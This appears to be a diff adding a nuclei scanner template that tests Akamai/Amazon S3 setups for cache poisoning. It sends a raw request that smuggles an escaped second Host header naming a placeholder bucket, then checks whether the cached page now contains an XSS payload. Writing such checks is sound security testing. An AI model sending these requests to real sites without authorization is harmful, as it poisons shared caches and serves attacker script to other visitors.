@@ -1,0 +1,35 @@
+id: akamai-s3-cache-poisoning
+info:
+  name: Akamai/Amazon S3 - Cache Poisoning
+  severity: high
+  tags:
+  - cache
+  - poisoning
+  - xss
+  - akamai
+  - s3
+  - misconfig
+  - vuln
+requests:
+- raw:
+  - 'GET /nuclei.svg?{{rand}}=x HTTP/1.1
+
+    Host: {{Hostname}}
+
+    {{escape}}Host: {{bucket}}
+
+
+    '
+  - 'GET /nuclei.svg?{{rand}}=x HTTP/1.1
+
+    Host: {{Hostname}}
+
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "alert(document.domain)")
+    - status_code_2 == 200
+    condition: and
